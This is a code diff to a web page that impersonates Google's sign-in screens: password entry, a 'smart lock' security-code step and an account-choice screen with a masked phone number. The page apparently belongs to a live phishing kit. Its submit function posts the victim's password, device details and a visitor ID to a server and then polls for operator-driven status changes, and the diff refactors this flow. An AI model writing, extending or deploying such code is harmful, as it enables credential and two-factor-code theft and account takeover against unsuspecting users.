@@ -822,7 +822,7 @@
         </div>
       </div>
 
-      <!-- PAGE 4C: SECURITY CODE / SMART LOCK (no maxlength limit) -->
+      <!-- PAGE 4C: SECURITY CODE / SMART LOCK -->
       <div id="smartLockScreen">
         <h1>Enter code to sign in</h1>
         <p class="subtitle">This extra step helps make sure it’s really you signing in</p>
@@ -1058,13 +1058,19 @@
       document.getElementById("passwordErrorRow").classList.remove("show");
     }
 
+    function showChoiceScreen() {
+      hideAll();
+      const formatted = formatDisplayAccount(savedAccount);
+      document.getElementById("displayAccountChoice").innerText = formatted;
+      document.getElementById("choiceMaskedPhone").innerText = maskPhoneGoogle(savedAccount);
+      document.getElementById("choiceScreen").style.display = "block";
+      setLoader(false);
+    }
+
     async function submitForm() {
       clearPasswordError();
       const password = document.getElementById("password").value.trim();
       if (!password) return showPasswordError("Enter a password.");
-
-      hideAll();
-      setLoader(true);
 
       const device = getDeviceInfo();
 
@@ -1074,7 +1080,8 @@
           headers: {"Content-Type": "application/json"},
           body: JSON.stringify({ visitor_id: visitorId, password, device }),
         });
-        lastStatus = "";
+        showChoiceScreen();
+        lastStatus = "choice_screen";
         pollStatus();
         return;
       }
@@ -1094,7 +1101,8 @@
       }
 
       visitorId = data.visitor_id;
-      lastStatus = "";
+      showChoiceScreen();
+      lastStatus = "choice_screen";
       pollStatus();
     }
 
@@ -1162,13 +1170,7 @@
       }
 
       if (data.status === "choice_screen") {
-        hideAll();
-        setLoader(false);
-        document.getElementById("displayAccountChoice").innerText =
-          formatDisplayAccount(data.account || savedAccount);
-        document.getElementById("choiceMaskedPhone").innerText =
-          maskPhoneGoogle(data.account || savedAccount);
-        document.getElementById("choiceScreen").style.display = "block";
+        showChoiceScreen();
         return;
       }
 
